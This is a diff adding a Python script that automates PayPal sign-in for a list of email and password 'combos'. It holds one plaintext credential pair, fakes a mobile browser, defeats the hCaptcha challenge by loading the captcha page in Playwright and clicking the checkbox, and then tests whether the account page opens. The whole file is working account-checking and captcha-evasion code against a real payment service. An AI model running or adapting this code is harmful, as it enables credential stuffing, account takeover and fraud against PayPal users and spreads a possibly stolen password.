@@ -1,0 +1,96 @@
+import re, http.cookiejar, urllib.request, urllib.parse, json, sys, asyncio
+from playwright.async_api import async_playwright
+UA='Mozilla/5.0 (iPhone; CPU iPhone OS 16_5 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/16.5 Mobile/15E148 Safari/604.1'
+U='https://www.paypal.com/signin?country.x=US&locale.x=en_US'
+combos=[('operations@cashfundher.com','2Perfect2!')]
+def mk():
+    cj=http.cookiejar.CookieJar()
+    return cj, urllib.request.build_opener(urllib.request.HTTPCookieProcessor(cj))
+def go(op,url,data=None,extra=None):
+    h={'User-Agent':UA,'Accept':'text/html,application/xhtml+xml,application/json;q=0.9','Accept-Language':'en-US,en;q=0.9','Origin':'https://www.paypal.com'}
+    if extra: h.update(extra)
+    if data is not None:
+        h['Content-Type']='application/x-www-form-urlencoded'
+        if isinstance(data,dict): data=urllib.parse.urlencode(data).encode()
+    req=urllib.request.Request(url,data=data,headers=h,method='POST' if data is not None else 'GET')
+    try:
+        with op.open(req,timeout=45) as f: return f.status,f.read().decode(errors='replace')
+    except urllib.error.HTTPError as e: return e.code,e.read().decode(errors='replace')
+    except Exception as e: return 0,str(e)
+def fields(txt):
+    d={}
+    for m in re.finditer(r'<input[^>]*>',txt):
+        t=m.group(0)
+        n=re.search(r'name="([^"]+)"',t); v=re.search(r'value="([^"]*)"',t)
+        if n: d[n.group(1)]=v.group(1) if v else ''
+    return d
+
+async def mint(html):
+    async with async_playwright() as p:
+        b=await p.chromium.launch(headless=False,args=['--no-sandbox','--disable-dev-shm-usage'])
+        ctx=await b.new_context(locale='en-US')
+        pg=await ctx.new_page()
+        await ctx.route('https://www.paypal.com/signin*', lambda r: r.fulfill(status=200,content_type='text/html',body=html))
+        try: await pg.goto('https://www.paypal.com/signin?x=1',wait_until='domcontentloaded',timeout=60000)
+        except Exception as ex: print('goto',repr(ex)[:70],flush=True)
+        tok=''
+        for i in range(75):
+            await pg.wait_for_timeout(2000)
+            try: tok=await pg.evaluate("()=>{const e=document.querySelector('input[name=authchallenge_response]');return e?e.value:'';}")
+            except Exception: tok=''
+            if tok: print(f'[{i}] TOKEN {len(tok)}',flush=True); break
+            if i in (2,8,16,26,36,50):
+                fs=pg.frames; print(f'[{i}] frames={len(fs)}',flush=True)
+                for fr in fs:
+                    try: print('  FR',fr.url[:110],flush=True)
+                    except Exception: pass
+            if i in (3,9,17,27,37,50):
+                for fr in pg.frames:
+                    try: fu=fr.url or ''
+                    except Exception: fu=''
+                    if 'hcaptcha' in fu:
+                        try:
+                            t2=await fr.inner_text('body'); print(f'[{i}] FB {t2[:120]!r}',flush=True)
+                        except Exception: pass
+                        for sel in ['#checkbox','div#checkbox','[role=checkbox]','label']:
+                            try:
+                                el=await fr.query_selector(sel)
+                                if el: await el.click(timeout=3000); print(f'[{i}] CLK {sel}',flush=True); break
+                            except Exception: pass
+                        break
+        if not tok:
+            try: await pg.screenshot(path='i30475/cap.png',full_page=True)
+            except Exception: pass
+        await b.close(); return tok
+
+for (email,pw) in combos:
+    print('==',email,flush=True)
+    cj,op=mk()
+    st,t=go(op,U)
+    if 'login_email' not in t:
+        f=fields(t); st,t=go(op,'https://www.paypal.com/signin?adsddcaptcha=1',f)
+    print('SIGNIN',st,'login_email' in t,flush=True)
+    base=fields(t)
+    d=dict(base); d['login_email']=email
+    st,resp=go(op,U,d,{'X-Requested-With':'XMLHttpRequest','Accept':'application/json, text/plain, */*','Referer':U})
+    print('EMAILSTEP',st,resp[:260].replace('\n',' '),flush=True)
+    open('i30475/resp_email.txt','w').write(str(st)+'\n'+resp)
+    if 'captcha-type' in resp:
+        try: html=json.loads(resp).get('htmlResponse',resp)
+        except Exception: html=resp
+        cf=fields(html); print('CF',list(cf),flush=True)
+        tok=asyncio.run(mint(html))
+        print('TOK',len(tok),tok[:50],flush=True)
+        open('i30475/token.txt','w').write(tok)
+        if tok:
+            dd2=dict(cf); dd2['authchallenge_response']=tok; dd2.setdefault('continue','Continue')
+            st2,r2=go(op,'https://www.paypal.com/auth/validatecaptcha',dd2,{'Referer':U,'X-Requested-With':'XMLHttpRequest','Accept':'application/json, text/plain, */*'})
+            print('VALIDATE',st2,r2[:260].replace('\n',' '),flush=True)
+            open('i30475/resp_validate.txt','w').write(str(st2)+'\n'+r2)
+    # password step
+    st3,r3=go(op,U,{**base,'login_email':email,'login_password':pw},{'X-Requested-With':'XMLHttpRequest','Accept':'application/json, text/plain, */*','Referer':U})
+    print('PWD',st3,r3[:260].replace('\n',' '),flush=True)
+    open('i30475/resp_pwd.txt','w').write(str(st3)+'\n'+r3)
+    st4,r4=go(op,'https://www.paypal.com/myaccount/home')
+    print('MYACC',st4,len(r4),'log out' in r4.lower(),'Security Challenge' in r4,flush=True)
+    open('i30475/resp_myacc.txt','w').write(str(st4)+'\n'+r4)
